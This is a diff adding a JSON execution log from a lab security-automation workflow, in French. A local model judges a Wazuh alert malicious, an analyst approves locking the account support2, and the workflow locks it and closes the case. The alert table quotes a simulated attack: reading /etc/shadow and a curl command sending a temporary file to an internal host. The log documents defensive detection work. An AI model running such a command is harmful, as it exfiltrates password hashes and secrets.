+      "action_error": null
+    },
+    {
+      "action_ref": "avis_ia",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:02:44.759418Z",
+      "close_time": "2026-12-28T19:02:50.731311Z",
+      "action_result": {
+        "data": {
+          "created_at": "2026-12-28T19:02:51.385748Z",
+          "done": true,
+          "done_reason": "stop",
+          "eval_count": 101,
+          "eval_duration": 4295479000,
+          "load_duration": 3195900,
+          "message": {
+            "content": "{ \"action\": \"verrouiller_compte\", \"confiance\": 95, \"resume\": \"Un compte support2 a été créé à 19:01:54. À 19:01:58, un accès à /etc/shadow est détecté. À 19:02:02, un fichier est envoyé vers l'extérieur via curl.\", \"verdict\": \"malveillant\" }",
+            "role": "assistant"
+          },
+          "model": "qwen3:4b-instruct",
+          "prompt_eval_cached_count": 283,
+          "prompt_eval_count": 557,
+          "prompt_eval_duration": 622046000,
+          "total_duration": 5038854600
+        },
+        "headers": {
+          "content-length": "601",
+          "content-type": "application/json; charset=utf-8",
+          "date": "Mon, 28 Dec 2026 19:02:51 GMT"
+        },
+        "status_code": 200
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "lire_avis",
+      "action_name": "core.script.run_python",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:02:50.752414Z",
+      "close_time": "2026-12-28T19:02:51.434478Z",
+      "action_result": {
+        "confiance": 95,
+        "propose": true,
+        "resume": "Un compte support2 a été créé à 19:01:54. À 19:01:58, un accès à /etc/shadow est détecté. À 19:02:02, un fichier est envoyé vers l'extérieur via curl.",
+        "verdict": "malveillant"
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "avis",
+      "action_name": "core.transform.reshape",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:02:51.454065Z",
+      "close_time": "2026-12-28T19:02:51.836957Z",
+      "action_result": {
+        "confiance": 95,
+        "propose": true,
+        "resume": "Un compte support2 a été créé à 19:01:54. À 19:01:58, un accès à /etc/shadow est détecté. À 19:02:02, un fichier est envoyé vers l'extérieur via curl.",
+        "verdict": "malveillant"
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "ouvrir_dossier",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:02:51.855891Z",
+      "close_time": "2026-12-28T19:02:56.492984Z",
+      "action_result": {
+        "data": {
+          "_createdAt": 1798484575068,
+          "_createdBy": "workflows@soar.labo",
+          "_id": "~40972448",
+          "_type": "Case",
+          "access": {
+            "_kind": "OrganisationAccessKind"
+          },
+          "assignee": "workflows@soar.labo",
+          "customFields": [],
+          "description": "**Alerte Wazuh** 1798484514.355868, règle 5902, 2026-12-28T19:01:54.575+0000\n\n## Avis généré par IA, à vérifier\n\nVerdict : **malveillant**, confiance annoncée 95 sur 100.\n\nUn compte support2 a été créé à 19:01:54. À 19:01:58, un accès à /etc/shadow est détecté. À 19:02:02, un fichier est envoyé vers l'extérieur via curl.\n\nModèle local qwen3:4b-instruct. Il peut se tromper : compare avec les alertes ci-dessous.\n\n## Alertes de la machine, 3 dernières minutes\n\n| Heure UTC | Règle | Description | Détail |\n| --- | --- | --- | --- |\n| 19:01:54 | 5402 | Successful sudo to ROOT executed. | /usr/bin/bash scenarios/s3-compte.sh |\n| 19:01:54 | 5903 | Group (or user) deleted from the system. |  |\n| 19:01:54 | 5902 | New user added to the system. | support2 |\n| 19:01:54 | 5555 | PAM: User changed password. | support2 |\n| 19:01:54 | 5901 | New group added to the system. |  |\n| 19:01:58 | 100300 | Lecture de /etc/shadow, les empreintes des mots de passe | /usr/bin/cat lit /etc/shadow |\n| 19:02:02 | 100311 | Envoi de fichier vers l'extérieur avec curl | curl -fsS -m 15 --data-binary @/tmp/tmp.6eeNuC8Uj0 http://192.168.42.30:8000/ |\n\n## Derniers dossiers de cette machine\n\nn° 9 Compte support2 créé sur victime, New\nn° 8 Fichier malveillant sur victime, New\nn° 5 Fichier malveillant sur victime, TruePositive\n",
+          "extraData": {},
+          "flag": false,
+          "newDate": 1798484574132,
+          "number": 10,
+          "pap": 2,
+          "papLabel": "AMBER",
+          "severity": 3,
+          "severityLabel": "HIGH",
+          "stage": "New",
+          "startDate": 1798484574131,
+          "status": "New",
+          "tags": [
+            "T1136.001",
+            "agent:001",
+            "avis-ia:malveillant",
+            "compte-cree"
+          ],
+          "timeToDetect": 1,
+          "title": "Compte support2 créé sur victime",
+          "tlp": 2,
+          "tlpLabel": "AMBER",
+          "userPermissions": [
+            "manageCase/create",
+            "manageOrchestrator/readWorkflows",
+            "manageAlert/update",
+            "manageOrchestrator/deleteWorkflows",
+            "manageOrchestrator/deleteVariables",
+            "manageProcedure",
+            "managePage",
+            "manageObservable",
+            "manageCase/delete",
+            "manageCaseReport",
+            "manageAlert/delete",
+            "accessTheHiveFS",
+            "manageDashboard",
+            "manageKnowledgeBase",
+            "manageAction",
+            "manageOrchestrator/writeWorkflows",
+            "manageShare",
+            "manageAnalyse",
+            "manageFunction/invoke",
+            "manageTask",
+            "manageCase/merge",
+            "manageOrchestrator/readVariables",
+            "manageCustomEvent",
+            "manageAlert/import",
+            "manageCase/changeOwnership",
+            "manageComment",
+            "manageAlert/reopen",
+            "manageOrchestrator/writeVariables",
+            "manageAlert/create",
+            "manageCase/update",
+            "manageCase/reopen"
+          ]
+        },
+        "headers": {
+          "content-length": "2629",
+          "content-type": "application/json",
+          "date": "Mon, 28 Dec 2026 19:02:55 GMT",
+          "permissions-policy": "camera=(), microphone=(), geolocation=()",
+          "referrer-policy": "strict-origin-when-cross-origin",
+          "request-id": "d58f64a88918a203:-35601e26:1a2bdb08f83:-8000:793",
+          "trace-id": "2a1d94cdc8f1fd40",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "DENY",
+          "x-permitted-cross-domain-policies": "none"
+        },
+        "status_code": 201
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "demander_accord",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:02:56.559410Z",
+      "close_time": "2026-12-28T19:02:59.726200Z",
+      "action_result": {
+        "data": {
+          "_createdAt": 1798484578480,
+          "_createdBy": "workflows@soar.labo",
+          "_id": "~40976544",
+          "_type": "Task",
+          "description": "L'IA propose de verrouiller le compte `support2`. Tu décides en changeant l'état de cette tâche :\n\n- **Terminée (Completed)** : accord, le compte est verrouillé.\n- **Annulée (Cancel)** : refus, rien n'est touché.\n\nSans réponse sous 30 minutes, rien n'est touché et le dossier est escaladé.\n",
+          "extraData": {},
+          "flag": false,
+          "group": "Décision",
+          "mandatory": true,
+          "order": 1,
+          "status": "InProgress",
+          "title": "Verrouiller le compte support2 ?"
+        },
+        "headers": {
+          "content-length": "559",
+          "content-type": "application/json",
+          "date": "Mon, 28 Dec 2026 19:02:58 GMT",
+          "permissions-policy": "camera=(), microphone=(), geolocation=()",
+          "referrer-policy": "strict-origin-when-cross-origin",
+          "request-id": "d58f64a88918a203:-35601e26:1a2bdb08f83:-8000:809",
+          "trace-id": "82507d55d74f0540",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "DENY",
+          "x-permitted-cross-domain-policies": "none"
+        },
+        "status_code": 201
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "attendre_decision",
+      "action_name": "core.http_poll",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:02:59.783019Z",
+      "close_time": "2026-12-28T19:07:03.749188Z",
+      "action_result": {
+        "data": [
+          {
+            "_createdAt": 1798484578480,
+            "_createdBy": "workflows@soar.labo",
+            "_id": "~40976544",
+            "_type": "Task",
+            "_updatedAt": 1798484815747,
+            "_updatedBy": "analyste@soar.labo",
+            "description": "L'IA propose de verrouiller le compte `support2`. Tu décides en changeant l'état de cette tâche :\n\n- **Terminée (Completed)** : accord, le compte est verrouillé.\n- **Annulée (Cancel)** : refus, rien n'est touché.\n\nSans réponse sous 30 minutes, rien n'est touché et le dossier est escaladé.\n",
+            "endDate": 1798484815724,
+            "extraData": {},
+            "flag": false,
+            "group": "Décision",
+            "mandatory": true,
+            "order": 1,
+            "startDate": 1798484815724,
+            "status": "Completed",
+            "timeToHandle": 0,
+            "title": "Verrouiller le compte support2 ?"
+          }
+        ],
+        "headers": {
+          "content-type": "application/json",
+          "date": "Mon, 28 Dec 2026 19:07:03 GMT",
+          "permissions-policy": "camera=(), microphone=(), geolocation=()",
+          "referrer-policy": "strict-origin-when-cross-origin",
+          "request-time": "4",
+          "trace-id": "988e0d9bbb887869",
+          "transfer-encoding": "chunked",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "DENY",
+          "x-permitted-cross-domain-policies": "none"
+        },
+        "status_code": 200
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "consigner_decision",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:07:03.770195Z",
+      "close_time": "2026-12-28T19:07:05.790568Z",
+      "action_result": {
+        "data": {
+          "_id": "~16576",
+          "_type": "Comment",
+          "createdAt": 1798484824657,
+          "createdBy": "workflows@soar.labo",
+          "external": false,
+          "extraData": {},
+          "isEdited": false,
+          "message": "Décision : accord, par analyste@soar.labo."
+        },
+        "headers": {
+          "content-length": "199",
+          "content-type": "application/json",
+          "date": "Mon, 28 Dec 2026 19:07:05 GMT",
+          "permissions-policy": "camera=(), microphone=(), geolocation=()",
+          "referrer-policy": "strict-origin-when-cross-origin",
+          "request-id": "d58f64a88918a203:-35601e26:1a2bdb08f83:-8000:1108",
+          "trace-id": "2adea9579b675beb",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "DENY",
+          "x-permitted-cross-domain-policies": "none"
+        },
+        "status_code": 201
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "session_wazuh",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:07:05.843722Z",
+      "close_time": "2026-12-28T19:07:06.853576Z",
+      "action_result": {
+        "data": {
+          "data": {
+            "token": "[REDACTED]"
+          },
+          "error": "[REDACTED]"
+        },
+        "headers": {
+          "cache-control": "[REDACTED]",
+          "content-length": "[REDACTED]",
+          "content-security-policy": "[REDACTED]",
+          "content-type": "[REDACTED]",
+          "date": "[REDACTED]",
+          "referrer-policy": "[REDACTED]",
+          "server": "[REDACTED]",
+          "strict-transport-security": "[REDACTED]",
+          "x-content-type-options": "[REDACTED]",
+          "x-frame-options": "[REDACTED]",
+          "x-xss-protection": "[REDACTED]"
+        },
+        "status_code": "[REDACTED]"
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "verrouiller",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:07:06.900379Z",
+      "close_time": "2026-12-28T19:07:07.779353Z",
+      "action_result": {
+        "data": {
+          "data": {
+            "affected_items": [
+              "001"
+            ],
+            "failed_items": [],
+            "total_affected_items": 1,
+            "total_failed_items": 0
+          },
+          "error": 0,
+          "message": "AR command was sent to all agents"
+        },
+        "headers": {
+          "cache-control": "no-store",
+          "content-length": "169",
+          "content-security-policy": "none",
+          "content-type": "application/json",
+          "date": "Mon, 28 Dec 2026 19:07:07 GMT",
+          "referrer-policy": "no-referrer, strict-origin-when-cross-origin",
+          "server": "Wazuh",
+          "strict-transport-security": "max-age=63072000; includeSubdomains",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "deny",
+          "x-xss-protection": "0"
+        },
+        "status_code": 200
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "verifier",
+      "action_name": "core.http_poll",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:07:07.799833Z",
+      "close_time": "2026-12-28T19:07:23.747785Z",
+      "action_result": {
+        "data": {
+          "_shards": {
+            "failed": 0,
+            "skipped": 2,
+            "successful": 3,
+            "total": 3
+          },
+          "hits": {
+            "hits": [
+              {
+                "_id": "doQMvqIBp-645FbuvWPF",
+                "_index": "wazuh-alerts-4.x-2026.12.28",
+                "_score": null,
+                "_source": {
+                  "id": "1798484828.361997",
+                  "rule": {
+                    "id": "657"
+                  },
+                  "timestamp": "2026-12-28T19:07:08.751+0000"
+                },
+                "sort": [
+                  1798484828751
+                ]
+              }
+            ],
+            "max_score": null,
+            "total": {
+              "relation": "eq",
+              "value": 1
+            }
+          },
+          "timed_out": false,
+          "took": 29
+        },
+        "headers": {
+          "content-length": "367",
+          "content-type": "application/json; charset=UTF-8"
+        },
+        "status_code": 200
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "clore",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:07:23.768169Z",
+      "close_time": "2026-12-28T19:07:25.868254Z",
+      "action_result": {
+        "data": null,
+        "headers": {
+          "date": "Mon, 28 Dec 2026 19:07:25 GMT",
+          "permissions-policy": "camera=(), microphone=(), geolocation=()",
+          "referrer-policy": "strict-origin-when-cross-origin",
+          "request-id": "d58f64a88918a203:-35601e26:1a2bdb08f83:-8000:1114",
+          "trace-id": "dee68fdf431fe2a0",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "DENY",
+          "x-permitted-cross-domain-policies": "none"
+        },
+        "status_code": 204
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "__workflow_completed__",
+      "action_name": "__workflow_completed__",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:07:25.888256Z",
+      "close_time": "2026-12-28T19:07:25.888256Z",
+      "action_result": {
+        "environment": "default",
+        "logical_time": "2026-12-28T19:01:55.468859+00:00",
+        "trigger_chain": [],
+        "tunnel": null,
+        "wf_exec_id": "wf_7Fq0cmMCY4EJbEh5DfuKpm/exec_2wYblYvODrNperDlo0L3HI",
+        "wf_id": "fbf2bb90-c206-4b37-a6e8-40e3987ce0bc",
+        "wf_run_id": "01a2be07-da93-4d61-9c34-6814fb304c34"
+      },
+      "action_error": null
+    }
+  ]
+}
